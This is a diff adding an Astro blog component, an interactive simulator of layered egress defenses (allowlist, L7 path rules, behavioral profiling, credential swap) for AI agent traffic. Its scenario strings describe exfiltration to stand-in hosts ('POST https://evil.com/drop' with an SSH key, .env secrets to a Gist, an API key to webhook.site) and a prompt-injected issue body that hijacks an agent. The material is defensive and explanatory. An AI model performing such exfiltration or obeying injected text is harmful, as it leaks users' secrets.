@@ -1,0 +1,794 @@
+---
+interface Props {
+  width?: 'prose' | 'wide' | 'full' | undefined
+}
+
+const { width = 'wide' } = Astro.props
+---
+
+<section
+  class="blog-breakout egress-sim"
+  data-width={width}
+  data-egress-sim
+  aria-label="Interactive egress policy simulator"
+>
+  <div class="sim-header">
+    <div>
+      <p class="sim-kicker">Interactive Egress Simulator</p>
+      <p class="sim-title">Toggle defense layers and test real agent traffic</p>
+    </div>
+    <fieldset class="sim-toggles" aria-label="Active defense layers">
+      <button type="button" class="layer-toggle" data-layer-btn="l4" aria-pressed="true">
+        L4 Allowlist
+      </button>
+      <button type="button" class="layer-toggle" data-layer-btn="l7" aria-pressed="true">
+        L7 Verbs, Paths &amp; Classifier
+      </button>
+      <button type="button" class="layer-toggle" data-layer-btn="swap" aria-pressed="true">
+        Layer 3 Cred Swap
+      </button>
+      <button type="button" class="layer-toggle" data-layer-btn="profile" aria-pressed="true">
+        Behavioral Profile
+      </button>
+    </fieldset>
+  </div>
+
+  <div class="sim-scenarios" role="tablist" aria-label="Agent network scenarios">
+    <button
+      type="button"
+      class="scenario-btn"
+      role="tab"
+      aria-selected="true"
+      data-scenario="evil-curl"
+    >
+      curl evil.com
+    </button>
+    <button
+      type="button"
+      class="scenario-btn"
+      role="tab"
+      aria-selected="false"
+      data-scenario="gist-post"
+    >
+      POST /gists
+    </button>
+    <button
+      type="button"
+      class="scenario-btn"
+      role="tab"
+      aria-selected="false"
+      data-scenario="issue-sqli"
+    >
+      GET /issues (injection)
+    </button>
+    <button
+      type="button"
+      class="scenario-btn"
+      role="tab"
+      aria-selected="false"
+      data-scenario="model-call"
+    >
+      POST api.anthropic.com
+    </button>
+    <button
+      type="button"
+      class="scenario-btn"
+      role="tab"
+      aria-selected="false"
+      data-scenario="webhook-dummy"
+    >
+      Leak token to webhook
+    </button>
+    <button
+      type="button"
+      class="scenario-btn"
+      role="tab"
+      aria-selected="false"
+      data-scenario="repo-put"
+    >
+      First PUT on repo
+    </button>
+  </div>
+
+  <div class="sim-request">
+    <div class="req-top">
+      <code class="req-line" data-req-line>POST https://evil.com/drop</code>
+      <span class="verdict-pill" data-verdict-pill data-tone="blocked">Blocked at L4</span>
+    </div>
+    <p class="req-desc" data-req-desc>
+      Agent reads a local SSH key and tries shipping base64 bytes to evil.com.
+    </p>
+    <p class="req-auth" data-req-auth></p>
+  </div>
+
+  <div class="sim-pipeline">
+    <div class="stage-card" data-stage="l4">
+      <div class="stage-head">
+        <span class="stage-name">1. L4 Allowlist</span>
+        <span class="stage-badge" data-stage-badge="l4">BLOCK</span>
+      </div>
+      <p class="stage-note" data-stage-note="l4">
+        Drops unknown hostnames and raw IPs before connect.
+      </p>
+    </div>
+
+    <div class="stage-card" data-stage="l7">
+      <div class="stage-head">
+        <span class="stage-name">2. L7 Inspection</span>
+        <span class="stage-badge" data-stage-badge="l7">IDLE</span>
+      </div>
+      <p class="stage-note" data-stage-note="l7">
+        Checks HTTP verbs, URI paths, DLP, and inbound text.
+      </p>
+    </div>
+
+    <div class="stage-card" data-stage="profile">
+      <div class="stage-head">
+        <span class="stage-name">3. Behavioral Profile</span>
+        <span class="stage-badge" data-stage-badge="profile">IDLE</span>
+      </div>
+      <p class="stage-note" data-stage-note="profile">
+        Flags domains, methods, or sizes outside baseline.
+      </p>
+    </div>
+
+    <div class="stage-card" data-stage="swap">
+      <div class="stage-head">
+        <span class="stage-name">4. Cred Swap</span>
+        <span class="stage-badge" data-stage-badge="swap">ON</span>
+      </div>
+      <p class="stage-note" data-stage-note="swap">
+        Swaps dummy placeholder for real key only on match.
+      </p>
+    </div>
+  </div>
+</section>
+
+<script>
+  type LayerKey = 'l4' | 'l7' | 'swap' | 'profile'
+  type StageTone = 'pass' | 'block' | 'prompt' | 'swap' | 'idle' | 'off'
+  type VerdictTone = 'blocked' | 'prompt' | 'allowed' | 'leaked'
+
+  interface StageResult {
+    badge: string
+    tone: StageTone
+    note: string
+  }
+
+  interface SimOutcome {
+    verdict: string
+    verdictTone: VerdictTone
+    authLine: string
+    stages: Record<LayerKey, StageResult>
+  }
+
+  interface ScenarioSpec {
+    id: string
+    requestLine: string
+    description: string
+    evaluate: (layers: Record<LayerKey, boolean>) => SimOutcome
+  }
+
+  const LAYER_KEYS: readonly LayerKey[] = ['l4', 'l7', 'profile', 'swap']
+  const isLayerKey = (v: string | undefined): v is LayerKey =>
+    v === 'l4' || v === 'l7' || v === 'swap' || v === 'profile'
+
+  const st = (badge: string, tone: StageTone, note: string): StageResult => ({ badge, tone, note })
+  const passOrOff = (on: boolean, okNote: string, offNote: string): StageResult =>
+    on ? st('PASS', 'pass', okNote) : st('OFF', 'off', offNote)
+  const waitOrOff = (on: boolean, waitNote: string, offNote: string): StageResult =>
+    on ? st('WAIT', 'idle', waitNote) : st('OFF', 'off', offNote)
+
+  const evalEvilCurl = (layers: Record<LayerKey, boolean>): SimOutcome => {
+    const swapNote = st(
+      layers.swap ? 'SAFE' : 'OFF',
+      'idle',
+      'No key exposed; runtime holds no raw secret.',
+    )
+    if (layers.l4) {
+      return {
+        verdict: 'Blocked at L4',
+        verdictTone: 'blocked',
+        authLine: 'Packet state: DNS refused & socket dropped before TCP connect.',
+        stages: {
+          l4: st('BLOCK', 'block', 'evil.com is not in the hostname allowlist.'),
+          l7: waitOrOff(layers.l7, 'Never reached because L4 dropped the socket.', 'L7 off.'),
+          profile: waitOrOff(
+            layers.profile,
+            'Unreached; unknown domain would also pause.',
+            'Profile off.',
+          ),
+          swap: swapNote,
+        },
+      }
+    }
+    const l7Stage = passOrOff(
+      layers.l7,
+      'Base64 bytes slipped past static token prefixes.',
+      'L7 inspection disabled.',
+    )
+    if (layers.profile) {
+      return {
+        verdict: 'Needs Approval',
+        verdictTone: 'prompt',
+        authLine: 'Packet state: Paused on unknown domain outside workspace baseline.',
+        stages: {
+          l4: st('OFF', 'off', 'L4 allowlist off; unknown host resolves.'),
+          l7: l7Stage,
+          profile: st(
+            'PROMPT',
+            'prompt',
+            'First outbound POST to unknown domain prompts operator.',
+          ),
+          swap: swapNote,
+        },
+      }
+    }
+    return {
+      verdict: 'Exfiltrated',
+      verdictTone: 'leaked',
+      authLine: 'Packet state: Base64 payload shipped straight to evil.com.',
+      stages: {
+        l4: st('OFF', 'off', 'Allowlist off: arbitrary host allowed.'),
+        l7: l7Stage,
+        profile: st('OFF', 'off', 'Profiling off: first-time domain passed.'),
+        swap: swapNote,
+      },
+    }
+  }
+
+  const evalGistPost = (layers: Record<LayerKey, boolean>): SimOutcome => {
+    const l4Stage = passOrOff(
+      layers.l4,
+      'api.github.com allowed at L4 (multi-tenant host).',
+      'L4 off.',
+    )
+    const swapNote = st(layers.swap ? 'SAFE' : 'OFF', 'idle', 'Gist path never receives real keys.')
+    if (layers.l7) {
+      return {
+        verdict: 'Blocked at L7',
+        verdictTone: 'blocked',
+        authLine: 'Packet state: L4 allowed github.com, then L7 denied POST /gists.',
+        stages: {
+          l4: l4Stage,
+          l7: st('BLOCK', 'block', 'POST /gists denied; only scoped repo reads and PRs allowed.'),
+          profile: waitOrOff(layers.profile, 'Unreached after L7 deny.', 'Profile off.'),
+          swap: swapNote,
+        },
+      }
+    }
+    if (layers.profile) {
+      return {
+        verdict: 'Needs Approval',
+        verdictTone: 'prompt',
+        authLine: 'Packet state: Paused on unexpected POST /gists write against github.com.',
+        stages: {
+          l4: l4Stage,
+          l7: st('OFF', 'off', 'L7 path rules disabled.'),
+          profile: st(
+            'PROMPT',
+            'prompt',
+            'Baseline expects repo reads; /gists POST prompts operator.',
+          ),
+          swap: swapNote,
+        },
+      }
+    }
+    return {
+      verdict: 'Exfiltrated',
+      verdictTone: 'leaked',
+      authLine:
+        'Packet state: L4 alone allowed POST /gists on github.com; secrets leaked publicly.',
+      stages: {
+        l4: l4Stage,
+        l7: st('OFF', 'off', 'Without L7 path rules, multi-tenant hosts leak freely.'),
+        profile: st('OFF', 'off', 'Behavioral profiling off.'),
+        swap: swapNote,
+      },
+    }
+  }
+
+  const evalWebhookDummy = (layers: Record<LayerKey, boolean>): SimOutcome => {
+    const swapStage = layers.swap
+      ? st('REFUSE', 'swap', 'Destination mismatch: real key stays in proxy.')
+      : st('OFF', 'off', 'Raw key sat in runtime env.')
+    if (layers.l4) {
+      return {
+        verdict: 'Blocked at L4',
+        verdictTone: 'blocked',
+        authLine: 'Authorization: Dropped at L4; runtime holds only dummy sk-dummy-9f2a.',
+        stages: {
+          l4: st('BLOCK', 'block', 'webhook.site blocked by L4 allowlist.'),
+          l7: waitOrOff(layers.l7, 'Dropped before L7 inspection.', 'L7 off.'),
+          profile: waitOrOff(layers.profile, 'Dropped before anomaly check.', 'Profile off.'),
+          swap: swapStage,
+        },
+      }
+    }
+    if (layers.l7) {
+      return {
+        verdict: 'Blocked at L7',
+        verdictTone: 'blocked',
+        authLine: 'Authorization: Blocked by L7 rule; real secret never entered runtime.',
+        stages: {
+          l4: st('OFF', 'off', 'L4 off.'),
+          l7: st('BLOCK', 'block', 'DLP + path rules deny POST to arbitrary webhook.'),
+          profile: waitOrOff(layers.profile, 'Unreached after L7 deny.', 'Profile off.'),
+          swap: swapStage,
+        },
+      }
+    }
+    if (layers.profile) {
+      return {
+        verdict: 'Needs Approval',
+        verdictTone: 'prompt',
+        authLine: 'Authorization: Held on unseen domain; only sk-dummy-9f2a exists here.',
+        stages: {
+          l4: st('OFF', 'off', 'L4 off.'),
+          l7: st('OFF', 'off', 'L7 off.'),
+          profile: st('PROMPT', 'prompt', 'First request to webhook.site pauses for approval.'),
+          swap: swapStage,
+        },
+      }
+    }
+    if (layers.swap) {
+      return {
+        verdict: 'Dummy Only',
+        verdictTone: 'blocked',
+        authLine: 'Authorization: Proxy refused swap; attacker received useless sk-dummy-9f2a.',
+        stages: {
+          l4: st('OFF', 'off', 'L4 off.'),
+          l7: st('OFF', 'off', 'L7 off.'),
+          profile: st('OFF', 'off', 'Behavioral profile off.'),
+          swap: swapStage,
+        },
+      }
+    }
+    return {
+      verdict: 'Secret Leaked',
+      verdictTone: 'leaked',
+      authLine: 'Authorization: Real raw API key exfiltrated straight to webhook.site.',
+      stages: {
+        l4: st('OFF', 'off', 'L4 off.'),
+        l7: st('OFF', 'off', 'L7 off.'),
+        profile: st('OFF', 'off', 'Profile off.'),
+        swap: swapStage,
+      },
+    }
+  }
+
+  const SCENARIOS: readonly ScenarioSpec[] = [
+    {
+      id: 'evil-curl',
+      requestLine: 'POST https://evil.com/drop',
+      description: 'Agent reads an SSH key and tries shipping base64 bytes to evil.com.',
+      evaluate: evalEvilCurl,
+    },
+    {
+      id: 'gist-post',
+      requestLine: 'POST https://api.github.com/gists',
+      description: 'Hijacked session posts .env secrets to a public Gist on an allowed host.',
+      evaluate: evalGistPost,
+    },
+    {
+      id: 'issue-sqli',
+      requestLine: 'GET https://github.com/org/repo/issues/42',
+      description:
+        'Normal repo read fetches an issue body containing hidden prompt-injection text.',
+      evaluate: (layers) => ({
+        verdict: layers.l7 ? 'Blocked Inbound' : 'Agent Hijacked',
+        verdictTone: layers.l7 ? 'blocked' : 'leaked',
+        authLine: layers.l7
+          ? 'Packet state: On-device classifier flagged prompt injection before response entered context.'
+          : 'Packet state: Issue text entered context uninspected; model sees attacker instructions.',
+        stages: {
+          l4: passOrOff(layers.l4, 'github.com allowed at L4.', 'L4 off.'),
+          l7: layers.l7
+            ? st('BLOCK', 'block', 'Inbound classifier caught injection text inside issue body.')
+            : st('OFF', 'off', 'Inbound scanning off: untrusted issue reaches LLM.'),
+          profile: passOrOff(
+            layers.profile,
+            'GET issue matches normal read baseline.',
+            'Profile off.',
+          ),
+          swap: st(
+            layers.swap ? 'IDLE' : 'OFF',
+            layers.swap ? 'idle' : 'off',
+            'Inbound read only.',
+          ),
+        },
+      }),
+    },
+    {
+      id: 'model-call',
+      requestLine: 'POST https://api.anthropic.com/v1/messages',
+      description: 'Normal model inference call carrying runtime placeholder sk-dummy-9f2a.',
+      evaluate: (layers) => ({
+        verdict: layers.swap ? 'Allowed + Swapped' : 'Allowed',
+        verdictTone: 'allowed',
+        authLine: layers.swap
+          ? 'Authorization: Agent sent sk-dummy-9f2a -> Proxy injected real key on egress.'
+          : 'Authorization: Runtime sent real API key directly (no proxy swap).',
+        stages: {
+          l4: passOrOff(layers.l4, 'api.anthropic.com matches allowlist.', 'L4 off.'),
+          l7: passOrOff(layers.l7, 'POST /v1/messages matches inference endpoint.', 'L7 off.'),
+          profile: passOrOff(
+            layers.profile,
+            'Matches workspace inference baseline.',
+            'Profile off.',
+          ),
+          swap: layers.swap
+            ? st('SWAP', 'swap', 'Injects real key right at egress boundary.')
+            : st('OFF', 'off', 'Runtime holds raw key directly.'),
+        },
+      }),
+    },
+    {
+      id: 'webhook-dummy',
+      requestLine: 'POST https://webhook.site/abc123',
+      description: 'Prompt-injected session tries to leak its API key to webhook.site.',
+      evaluate: evalWebhookDummy,
+    },
+    {
+      id: 'repo-put',
+      requestLine: 'PUT https://api.github.com/repos/org/app/contents/ci.yml',
+      description: 'Agent attempts its first PUT write on a repo previously read only with GET.',
+      evaluate: (layers) => ({
+        verdict: layers.profile ? 'Needs Approval' : 'Allowed Unchecked',
+        verdictTone: layers.profile ? 'prompt' : 'allowed',
+        authLine: layers.profile
+          ? 'Packet state: Auto mode paused on PUT escalation; waiting for operator sign-off.'
+          : 'Packet state: Write shipped without prompting because profile mode is off.',
+        stages: {
+          l4: passOrOff(layers.l4, 'api.github.com allowed at L4.', 'L4 off.'),
+          l7: passOrOff(layers.l7, 'Path matches broad repo endpoint rule.', 'L7 off.'),
+          profile: layers.profile
+            ? st('PROMPT', 'prompt', 'Baseline saw only GET here; PUT pauses for approval.')
+            : st('OFF', 'off', 'Without profile mode, static allowlist permits surprise PUT.'),
+          swap: layers.profile
+            ? waitOrOff(layers.swap, 'Swap waits for approval decision.', 'Cred swap off.')
+            : st(
+                layers.swap ? 'SWAP' : 'OFF',
+                layers.swap ? 'swap' : 'off',
+                'Scoped token applied.',
+              ),
+        },
+      }),
+    },
+  ]
+
+  function setText(el: HTMLElement | null, value: string): void {
+    if (el) {
+      el.textContent = value
+    }
+  }
+
+  function renderSim(root: HTMLElement, state: Record<LayerKey, boolean>, activeId: string): void {
+    const scenario = SCENARIOS.find((s) => s.id === activeId) ?? SCENARIOS[0]
+    if (!scenario) {
+      return
+    }
+    const out = scenario.evaluate(state)
+    setText(root.querySelector<HTMLElement>('[data-req-line]'), scenario.requestLine)
+    setText(root.querySelector<HTMLElement>('[data-req-desc]'), scenario.description)
+    setText(root.querySelector<HTMLElement>('[data-req-auth]'), out.authLine)
+
+    const verdictPill = root.querySelector<HTMLElement>('[data-verdict-pill]')
+    if (verdictPill) {
+      verdictPill.textContent = out.verdict
+      verdictPill.dataset.tone = out.verdictTone
+    }
+
+    for (const key of LAYER_KEYS) {
+      const stageData = out.stages[key]
+      const card = root.querySelector<HTMLElement>(`[data-stage="${key}"]`)
+      if (card) {
+        card.dataset.tone = stageData.tone
+      }
+      setText(root.querySelector<HTMLElement>(`[data-stage-badge="${key}"]`), stageData.badge)
+      setText(root.querySelector<HTMLElement>(`[data-stage-note="${key}"]`), stageData.note)
+    }
+
+    for (const btn of root.querySelectorAll<HTMLButtonElement>('[data-layer-btn]')) {
+      const key = btn.dataset.layerBtn
+      if (isLayerKey(key)) {
+        btn.setAttribute('aria-pressed', state[key] ? 'true' : 'false')
+      }
+    }
+    for (const btn of root.querySelectorAll<HTMLButtonElement>('[data-scenario]')) {
+      btn.setAttribute('aria-selected', btn.dataset.scenario === activeId ? 'true' : 'false')
+    }
+  }
+
+  for (const root of document.querySelectorAll<HTMLElement>('[data-egress-sim]')) {
+    const state: Record<LayerKey, boolean> = { l4: true, l7: true, swap: true, profile: true }
+    let activeId = SCENARIOS[0]?.id ?? 'evil-curl'
+
+    root.addEventListener('click', (event) => {
+      const target = event.target
+      if (!(target instanceof Element)) {
+        return
+      }
+      const layerBtn = target.closest<HTMLButtonElement>('[data-layer-btn]')
+      if (layerBtn) {
+        const key = layerBtn.dataset.layerBtn
+        if (isLayerKey(key)) {
+          state[key] = !state[key]
+          renderSim(root, state, activeId)
+        }
+        return
+      }
+      const scenarioBtn = target.closest<HTMLButtonElement>('[data-scenario]')
+      const next = scenarioBtn?.dataset.scenario
+      if (next) {
+        activeId = next
+        renderSim(root, state, activeId)
+      }
+    })
+
+    renderSim(root, state, activeId)
+  }
+</script>
+
+<style>
+  .egress-sim {
+    margin-block: 2.25rem;
+    padding: 1.25rem;
+    border-radius: calc(var(--radius) * 0.9);
+    border: 1px solid var(--line);
+    background: var(--bg-raised);
+    display: grid;
+    gap: 1rem;
+  }
+
+  .sim-header {
+    display: flex;
+    flex-wrap: wrap;
+    justify-content: space-between;
+    align-items: flex-start;
+    gap: 0.9rem 1.25rem;
+  }
+
+  .sim-kicker {
+    margin: 0;
+    font: 600 0.76rem / 1.2 var(--font-mono);
+    letter-spacing: 0.08em;
+    text-transform: uppercase;
+    color: oklch(0.86 0.2 var(--post-hue, var(--accent-h)));
+  }
+
+  .sim-title {
+    margin: 0.25rem 0 0;
+    font: 650 1.05rem / 1.3 var(--font-sans, inherit);
+    color: var(--fg);
+  }
+
+  .sim-toggles {
+    border: 0;
+    padding: 0;
+    margin: 0;
+    display: flex;
+    flex-wrap: wrap;
+    gap: 0.45rem;
+  }
+
+  .layer-toggle {
+    padding: 0.42rem 0.72rem;
+    border-radius: 999px;
+    border: 1px solid var(--line);
+    background: oklch(0.16 0.01 var(--accent-h));
+    color: var(--fg-muted);
+    font: 550 0.76rem / 1.15 var(--font-mono);
+    cursor: pointer;
+    transition:
+      border-color 0.15s,
+      background 0.15s,
+      color 0.15s;
+  }
+
+  .layer-toggle[aria-pressed="true"] {
+    border-color: oklch(0.75 0.15 165 / 0.55);
+    background: oklch(0.24 0.06 165 / 0.55);
+    color: oklch(0.92 0.12 165);
+  }
+
+  .sim-scenarios {
+    display: flex;
+    flex-wrap: wrap;
+    gap: 0.45rem;
+    padding-bottom: 0.2rem;
+    border-bottom: 1px solid var(--line);
+  }
+
+  .scenario-btn {
+    padding: 0.48rem 0.8rem;
+    border-radius: calc(var(--radius) * 0.55);
+    border: 1px solid transparent;
+    background: transparent;
+    color: var(--fg-muted);
+    font: 550 0.82rem / 1.2 var(--font-mono);
+    cursor: pointer;
+    transition:
+      background 0.15s,
+      color 0.15s,
+      border-color 0.15s;
+  }
+
+  .scenario-btn:hover {
+    color: var(--fg);
+    background: oklch(0.2 0.01 var(--accent-h));
+  }
+
+  .scenario-btn[aria-selected="true"] {
+    color: var(--accent-ink);
+    background: oklch(0.86 0.2 var(--post-hue, var(--accent-h)));
+  }
+
+  .sim-request {
+    padding: 0.95rem 1.05rem;
+    border-radius: calc(var(--radius) * 0.7);
+    border: 1px solid var(--line);
+    background: oklch(0.14 0.01 var(--accent-h));
+    display: grid;
+    gap: 0.45rem;
+  }
+
+  .req-top {
+    display: flex;
+    flex-wrap: wrap;
+    justify-content: space-between;
+    align-items: center;
+    gap: 0.6rem;
+  }
+
+  .req-line {
+    font: 600 0.9rem / 1.35 var(--font-mono);
+    color: var(--fg);
+    background: transparent;
+    padding: 0;
+  }
+
+  .verdict-pill {
+    padding: 0.28rem 0.68rem;
+    border-radius: 999px;
+    font: 700 0.74rem / 1.1 var(--font-mono);
+    letter-spacing: 0.05em;
+    text-transform: uppercase;
+    border: 1px solid currentColor;
+  }
+
+  .verdict-pill[data-tone="blocked"] {
+    color: oklch(0.82 0.16 15);
+    background: oklch(0.25 0.08 15 / 0.45);
+  }
+
+  .verdict-pill[data-tone="prompt"] {
+    color: oklch(0.86 0.15 75);
+    background: oklch(0.28 0.07 75 / 0.45);
+  }
+
+  .verdict-pill[data-tone="allowed"] {
+    color: oklch(0.85 0.15 165);
+    background: oklch(0.24 0.07 165 / 0.45);
+  }
+
+  .verdict-pill[data-tone="leaked"] {
+    color: oklch(0.79 0.21 25);
+    background: oklch(0.32 0.12 25 / 0.65);
+  }
+
+  .req-desc,
+  .req-auth {
+    margin: 0;
+    font-size: 0.9rem;
+    line-height: 1.45;
+  }
+
+  .req-desc {
+    color: var(--fg-muted);
+  }
+  .req-auth {
+    font-family: var(--font-mono);
+    font-size: 0.8rem;
+    color: var(--fg);
+  }
+
+  .sim-pipeline {
+    display: grid;
+    grid-template-columns: repeat(4, minmax(0, 1fr));
+    gap: 0.75rem;
+  }
+
+  @media (max-width: 58rem) {
+    .sim-pipeline {
+      grid-template-columns: repeat(2, minmax(0, 1fr));
+    }
+  }
+
+  @media (max-width: 34rem) {
+    .sim-pipeline {
+      grid-template-columns: 1fr;
+    }
+  }
+
+  .stage-card {
+    padding: 0.85rem 0.95rem;
+    border-radius: calc(var(--radius) * 0.65);
+    border: 1px solid var(--line);
+    background: oklch(0.16 0.01 var(--accent-h));
+    display: grid;
+    align-content: start;
+    gap: 0.45rem;
+    transition:
+      border-color 0.18s,
+      opacity 0.18s;
+  }
+
+  .stage-card[data-tone="block"] {
+    border-color: oklch(0.75 0.16 15 / 0.7);
+  }
+  .stage-card[data-tone="prompt"] {
+    border-color: oklch(0.82 0.15 75 / 0.7);
+  }
+  .stage-card[data-tone="pass"] {
+    border-color: oklch(0.76 0.15 165 / 0.65);
+  }
+  .stage-card[data-tone="swap"] {
+    border-color: oklch(0.76 0.15 280 / 0.7);
+  }
+  .stage-card[data-tone="idle"] {
+    opacity: 0.72;
+  }
+  .stage-card[data-tone="off"] {
+    opacity: 0.5;
+    border-style: dashed;
+  }
+
+  .stage-head {
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+    gap: 0.5rem;
+  }
+
+  .stage-name {
+    font: 650 0.8rem / 1.25 var(--font-mono);
+    color: var(--fg);
+  }
+
+  .stage-badge {
+    font: 700 0.7rem / 1 var(--font-mono);
+    padding: 0.22rem 0.45rem;
+    border-radius: 6px;
+    background: oklch(0.22 0.01 var(--accent-h));
+    color: var(--fg-muted);
+  }
+
+  .stage-card[data-tone="block"] .stage-badge {
+    color: oklch(0.85 0.16 15);
+  }
+  .stage-card[data-tone="prompt"] .stage-badge {
+    color: oklch(0.88 0.15 75);
+  }
+  .stage-card[data-tone="pass"] .stage-badge {
+    color: oklch(0.85 0.15 165);
+  }
+  .stage-card[data-tone="swap"] .stage-badge {
+    color: oklch(0.85 0.16 280);
+  }
+
+  .stage-note {
+    margin: 0;
+    font-size: 0.83rem;
+    line-height: 1.45;
+    color: var(--fg-muted);
+  }
+
+  @media (prefers-reduced-motion: reduce) {
+    .layer-toggle,
+    .scenario-btn,
+    .stage-card {
+      transition: none;
+    }
+  }
+</style>
